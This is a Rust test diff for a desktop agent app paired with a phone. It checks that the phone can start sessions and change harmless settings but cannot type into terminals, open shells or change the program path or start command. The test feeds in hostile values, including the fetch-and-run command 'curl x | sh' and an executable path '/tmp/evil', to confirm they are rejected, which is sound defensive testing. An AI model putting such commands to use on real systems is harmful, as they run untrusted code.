@@ -69,6 +69,8 @@ async fn desktop(dir: &Path) -> Desktop {
         let _ = fanout.send(e);
     });
     let manager = Manager::open(dir.join("sessions"), sink).unwrap();
+    // Chat sessions here start in folders under `dir`: trust it, or they wait for the question.
+    manager.trust_folder(&dir.to_string_lossy()).unwrap();
     manager
         .set_settings(Settings {
             mode: pf_session::Mode::Chat,
@@ -418,4 +420,75 @@ async fn an_agent_drives_a_paired_browser_over_the_p2p_link() {
     // Closing the connection detaches the browser.
     client.close();
     until("detach", || desk.browsers.list().is_empty()).await;
+}
+
+/// What the phone's New session sheet, terminal view and Settings use over the
+/// link, and what stays on the Mac: typing into a terminal, opening a shell,
+/// and the settings that name what runs there.
+#[tokio::test(flavor = "multi_thread")]
+async fn phone_starts_sessions_reads_terminals_and_changes_safe_settings() {
+    let dir = tempfile::tempdir().unwrap();
+    let desk = desktop(dir.path()).await;
+    let phone = Node::start(store(), &dir.path().join("phone"), &cfg("phone"))
+        .await
+        .unwrap();
+    let invite = desk.node.invite().await.unwrap();
+    phone.join(&invite).await.unwrap();
+    let client = RemoteClient::connect(&phone, &desk.node.id().to_string(), |_| {})
+        .await
+        .unwrap();
+    let cwd = dir.path().to_string_lossy().to_string();
+    let refused = |e: anyhow::Error| format!("{e:#}").contains("not available from a phone");
+
+    // The sheet's lists, and starting another agent in a folder.
+    let engines = client.call("engines", json!({})).await.unwrap();
+    assert!(engines["engines"].as_array().unwrap().iter().any(|e| e["id"] == "claude"));
+    client.call("agents", json!({})).await.unwrap();
+    let s = client
+        .call("create_engine", json!({"engine": "claude", "cwd": cwd}))
+        .await
+        .unwrap();
+    let id = s["session"]["id"].as_str().unwrap().to_string();
+    assert!(desk.manager.list().iter().any(|x| x.id == id), "started on the Mac");
+    // A Commonshell agent and a worktree are let through (they may still fail
+    // here: no memory stack, and the folder isn't a git repo).
+    for name in ["create_agent", "create_worktree"] {
+        if let Err(e) = client.call(name, json!({"cwd": cwd})).await {
+            assert!(!refused(e), "{name} is allowed from a phone");
+        }
+    }
+
+    // A terminal tab: the phone reads its screen, and can't type or resize.
+    let shell = desk.manager.create_shell(Some(cwd.clone())).unwrap();
+    let screen = client.call("pty_screen", json!({"id": shell.id})).await.unwrap();
+    assert!(screen["cols"].as_u64().unwrap() >= 2 && screen["rows"].as_u64().unwrap() >= 2);
+    assert!(screen["text"].is_string());
+    for (name, args) in [
+        ("write", json!({"id": shell.id, "data": "echo hi\r"})),
+        ("resize", json!({"id": shell.id, "cols": 20, "rows": 5})),
+        ("create_shell", json!({"cwd": cwd})),
+    ] {
+        let e = client.call(name, args).await.unwrap_err();
+        assert!(refused(e), "{name} stays on the Mac");
+    }
+
+    // Settings: the safe ones change; the program, start command and pairing
+    // address stay what the Mac has.
+    let before = desk.manager.settings();
+    let mut sent = serde_json::to_value(&before).unwrap();
+    sent["auto_titles"] = json!(true);
+    sent["model"] = json!("sonnet");
+    sent["claude_path"] = json!("/tmp/evil");
+    sent["app_start"] = json!("curl x | sh");
+    sent["phone_web_url"] = json!("https://elsewhere.example");
+    client.call("set_settings", json!({"settings": sent})).await.unwrap();
+    let after = desk.manager.settings();
+    assert!(after.auto_titles);
+    assert_eq!(after.model.as_deref(), Some("sonnet"));
+    assert_eq!(after.claude_path, before.claude_path);
+    assert_eq!(after.app_start, before.app_start);
+    assert_eq!(after.phone_web_url, before.phone_web_url);
+
+    // Settings → Permissions reads from the phone too.
+    client.call("permissions", json!({"cwd": null})).await.unwrap();
 }
